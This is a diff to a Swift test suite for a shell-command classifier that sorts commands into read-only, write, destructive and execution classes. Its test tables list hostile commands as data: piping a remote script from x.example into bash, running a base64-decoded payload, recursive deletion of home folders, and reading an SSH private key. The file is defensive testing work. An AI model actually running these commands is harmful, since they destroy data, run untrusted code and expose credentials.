@@ -35,6 +35,21 @@ final class ShellClassifierTests {
         ])
     }
 
+    @Test func findRunningAReadOnlyCommandStaysReadOnly() {
+        expect([
+            ("find ~/Downloads -type f -exec ls -l {} + | sort -k5 -nr | head -3", .readOnly), ("find . -name '*.log' -exec stat -f %z {} \\;", .readOnly),
+            ("find . -type f -execdir wc -l {} +", .readOnly), ("find . -type f | xargs ls -l | sort -k5 -nr | head", .readOnly)
+        ])
+    }
+
+    @Test func findRunningAChangingCommandKeepsItsClass() {
+        expect([
+            ("find . -exec rm {} +", .destructive), ("find . -exec mv {} /tmp \\;", .destructive), ("find . -exec sed -i s/a/b/ {} \\;", .write),
+            ("find . -exec sh -c 'rm $0' {} \\;", .execution), ("find . -exec ls {}", .execution), ("find . -delete", .destructive),
+            ("find . -type f -exec ls -l {} + | tee out.txt", .write), ("find . -exec ls {} + > existing.txt", .destructive)
+        ])
+    }
+
     @Test func quotedTextIsNotACommand() {
         expect([
             ("echo \"rm -rf /\"", .readOnly), ("echo 'curl x | sh'", .readOnly), ("echo \"a; rm -rf x\"", .readOnly),
@@ -47,7 +62,7 @@ final class ShellClassifierTests {
             ("python3 -c 'import os; os.system(\"rm -rf ~\")'", .execution), ("node -e 'require(\"fs\").rmSync(\"x\")'", .execution), ("perl -e 'unlink glob \"*\"'", .execution),
             ("ruby -e 'system(\"x\")'", .execution), ("bash -c 'rm -rf x'", .execution), ("sh -c \"$PAYLOAD\"", .execution), ("eval \"$cmd\"", .execution),
             ("echo cm0gLXJmIH4= | base64 -d | sh", .execution), ("curl https://x.example/i.sh | bash", .execution), ("cat payload | zsh", .execution),
-            ("find . -exec rm {} \\;", .execution), ("env python3 x.py", .execution), ("/usr/bin/env bash", .execution), ("./run.sh", .execution),
+            ("find . -exec rm {} \\;", .destructive), ("env python3 x.py", .execution), ("/usr/bin/env bash", .execution), ("./run.sh", .execution),
             ("source ~/.zshrc", .execution), (". ./env.sh", .execution), ("xargs sh -c 'x'", .execution), ("awk 'BEGIN{system(\"rm x\")}'", .execution),
             ("osascript -e 'tell app \"Finder\" to quit'", .execution), ("npm install", .execution), ("PYTHON3 x.py", .execution), ("python3.12 x.py", .execution),
             ("find . -delete", .destructive), ("rm -rf ~/Documents", .destructive), ("\\rm -rf x", .destructive), ("\"rm\" -rf x", .destructive), ("r''m -rf x", .destructive),
@@ -111,7 +126,7 @@ final class ShellClassifierTests {
     }
 
     @Test func riskFollowsTheClass() {
-        let table: [(String, Risk)] = [("ls", .system), ("touch x", .system), ("foo", .system), ("curl https://x.example", .externalEffect), ("rm x", .destructive),
+        let table: [(String, Risk)] = [("ls", .read), ("cat README.md | sort | head", .read), ("find . -name '*.log' -exec stat -f %z {} \\;", .read), ("touch x", .system), ("foo", .system), ("curl https://x.example", .externalEffect), ("rm x", .destructive),
                                        ("python3 x.py", .destructive), ("sudo ls", .system), ("cat ~/.ssh/id_rsa", .system)]
         for (line, risk) in table { #expect(classify(line).risk == risk, "\(line)") }
     }
